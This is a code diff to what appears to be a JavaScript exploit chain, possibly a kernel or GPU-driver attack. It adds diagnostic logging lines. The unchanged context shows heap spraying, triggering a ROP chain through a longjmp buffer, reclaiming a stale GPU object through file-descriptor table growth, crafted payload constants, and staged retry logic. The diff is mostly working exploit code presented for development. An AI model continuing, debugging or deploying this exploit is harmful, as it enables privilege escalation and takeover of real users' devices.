@@ -809,6 +809,7 @@ async function boot_native_stage(handoff) {
       for (let s = 0; s < fr_keep.length; s++) fr_keep[s].length = 0;
       fr_keep.length = 0;
       beacon('FR-RELEASE', `sprays=${releasedSprays}`);
+      try { logger.info(`FR-RELEASE|sprays=${releasedSprays}`); } catch (ignore_direct_log) {}
       flush_beacons();
       try { probePost('FR-RELEASE', `sprays=${releasedSprays}`); } catch (ignore_fr_release_probe) {}
     } catch (ignore_release) {}
@@ -3063,6 +3064,7 @@ return;
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdPinL = stage_view.getUint32(RESULT_OFF, true), p12fdPinH = stage_view.getUint32(RESULT_OFF + 4, true);
     probePost('p12fd-cpupin', `res=0x${hex32(p12fdPinH)}${hex32(p12fdPinL)}`);
+    try { logger.info(`P12FD_CPUPIN|res=0x${hex32(p12fdPinH)}${hex32(p12fdPinL)}`); } catch (ignore_direct_log) {}
 
     // ==== Session 100: fd-table reclaim of stale GPU victim via 2048-entry grow ====
     const P12FD_CHAIN = p12_map_off + 0x4000;
@@ -3155,6 +3157,7 @@ return;
     const p12fdClL = stage_view.getUint32(RESULT_OFF + 0x28, true), p12fdClH = stage_view.getUint32(RESULT_OFF + 0x2c, true);
     const p12fdLastBL = stage_view.getUint32(RESULT_OFF, true), p12fdLastBH = stage_view.getUint32(RESULT_OFF + 4, true);
     probePost('p12fd-free-reclaim', `g1=0x${hex32(p12fdG1H)}${hex32(p12fdG1L)}|g2=0x${hex32(p12fdG2H)}${hex32(p12fdG2L)}|g3=0x${hex32(p12fdG3H)}${hex32(p12fdG3L)}|ftB=0x${hex32(p12fdFtBH)}${hex32(p12fdFtBL)}|ftB2=0x${hex32(p12fdFtB2H)}${hex32(p12fdFtB2L)}|lastB=0x${hex32(p12fdLastBH)}${hex32(p12fdLastBL)}|clB=0x${hex32(p12fdClH)}${hex32(p12fdClL)}`);
+    try { logger.info(`P12FD_FREE_RECLAIM|ftB=0x${hex32(p12fdFtBH)}${hex32(p12fdFtBL)}|ftB2=0x${hex32(p12fdFtB2H)}${hex32(p12fdFtB2L)}|lastB=0x${hex32(p12fdLastBH)}${hex32(p12fdLastBL)}|clB=0x${hex32(p12fdClH)}${hex32(p12fdClL)}`); } catch (ignore_direct_log) {}
 
     const P12FD_PAY0 = 0x20007ffffffffffn;
     const P12FD_PAY1 = 0x4000000001fffffn;
@@ -3560,6 +3563,7 @@ return;
       triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
       probePre('p12fd-rt1-t6');
       probePost('p12fd-retry-grow1', `last=0x${hex32(stage_view.getUint32(RESULT_OFF + 4, true))}${hex32(stage_view.getUint32(RESULT_OFF, true))}`);
+      try { logger.info('P12FD_RETRY1_GROW|last=0x' + hex32(stage_view.getUint32(RESULT_OFF + 4, true)) + hex32(stage_view.getUint32(RESULT_OFF, true))); } catch (ignore_direct_log) {}
       p12fdRetryStage = 1;
       p12fdMaxK = 12;
       p12fdMaxFd = 0x1000;
@@ -4848,6 +4852,7 @@ return;
       p12fdAll[255] = p12fdScan();
     }
     if (p12fdRetryStage === 1) probePost('p12fd-retry1-scan', 'payPages=' + p12fdPayCount());
+    if (p12fdRetryStage === 1) { try { logger.info('P12FD_RETRY1_SCAN|payPages=' + p12fdPayCount()); } catch (ignore_direct_log) {} }
     if (p12fdRetryStage === 1 && p12fdPayCount() === 0) {
       probePre('p12fd-retry2-start');
       p12fdBuildDup(450, p12_shm_fd);
@@ -4897,6 +4902,7 @@ return;
       triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
       probePre('p12fd-rt2-t11');
       probePost('p12fd-retry-grow2', `last=0x${hex32(stage_view.getUint32(RESULT_OFF + 4, true))}${hex32(stage_view.getUint32(RESULT_OFF, true))}`);
+      try { logger.info('P12FD_RETRY2_GROW|last=0x' + hex32(stage_view.getUint32(RESULT_OFF + 4, true)) + hex32(stage_view.getUint32(RESULT_OFF, true))); } catch (ignore_direct_log) {}
       p12fdRetryStage = 2;
       p12fdMaxK = 24;
       p12fdMaxFd = 0x2000;
@@ -6185,6 +6191,7 @@ return;
       p12fdAll[255] = p12fdScan();
     }
     if (p12fdRetryStage === 2) probePost('p12fd-retry2-scan', 'payPages=' + p12fdPayCount());
+    if (p12fdRetryStage === 2) { try { logger.info('P12FD_RETRY2_SCAN|payPages=' + p12fdPayCount()); } catch (ignore_direct_log) {} }
     if (p12fdRetryStage > 0) {
       p12WaitNs = 100000000;
       p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
